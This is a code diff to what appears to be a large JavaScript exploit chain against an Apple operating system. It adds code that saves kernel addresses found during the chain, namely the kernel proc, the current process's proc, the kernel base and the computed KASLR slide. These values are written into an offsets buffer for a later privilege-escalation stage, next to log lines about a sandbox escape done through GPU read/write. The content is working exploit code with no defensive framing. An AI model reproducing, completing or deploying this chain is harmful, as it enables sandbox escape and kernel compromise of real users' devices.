@@ -6462,6 +6462,7 @@
         // "kernel\0\0" as little-endian u64 = 0x00006C656E72656B
         if (comm_val === 0x00006C656E72656Bn) {
           kernproc_addr = base;
+          globalThis.kernproc_addr_global = kernproc_addr; // Save for pe_main
           LOG(`[SBX] >>> FOUND kernproc at ${base.hex()} (page ${pages_scanned}, candidate #${candidates})`);
           break;
         }
@@ -7841,6 +7842,21 @@
     // Entry 14: IOSurface remote address for marker communication (pe_main writes here)
     mpd_write64(new_func_offsets_buffer + idx * 0x8n, surface_address_remote);
     idx += 0x1n;
+    // Entry 15: kernel_base from sbx1's GPU PAC scan
+    let _sbx_kern_base = globalThis.kernel_base_global || 0n;
+    mpd_write64(new_func_offsets_buffer + idx * 0x8n, _sbx_kern_base);
+    idx += 0x1n;
+    // Entry 16: kernel_slide
+    let _sbx_kern_slide = _sbx_kern_base > 0n ? _sbx_kern_base - 0xFFFFFFF007004000n : 0n;
+    mpd_write64(new_func_offsets_buffer + idx * 0x8n, _sbx_kern_slide);
+    idx += 0x1n;
+    // Entry 17: kernproc address (kernel proc[0])
+    mpd_write64(new_func_offsets_buffer + idx * 0x8n, globalThis.kernproc_addr_global || 0n);
+    idx += 0x1n;
+    // Entry 18: our_proc address (current process proc)
+    mpd_write64(new_func_offsets_buffer + idx * 0x8n, globalThis.our_proc_global || 0n);
+    idx += 0x1n;
+    LOG(`[MPD] func_offsets: kernel_base=${_sbx_kern_base.hex()} slide=${_sbx_kern_slide.hex()} kernproc=${(globalThis.kernproc_addr_global||0n).hex()} our_proc=${(globalThis.our_proc_global||0n).hex()}`);
     // VERIFY func_offsets buffer writes by reading back each entry
     LOG("[MPD] Verifying func_offsets_buffer writes...");
     let verify_idx = 0n;
@@ -8287,6 +8303,7 @@
     } catch(e) { LOG("[SBX] sandbox_extension_issue_file test threw: " + e); }
     let our_proc = find_our_proc();
     if (is_kernel_addr(our_proc)) {
+      globalThis.our_proc_global = our_proc; // Save for pe_main
       let sbx_ok = sbx_escape(our_proc);
       if (sbx_ok) {
         LOG("[SBX] sandbox escape succeeded via GPU r/w, proceeding to spawn_pe()");
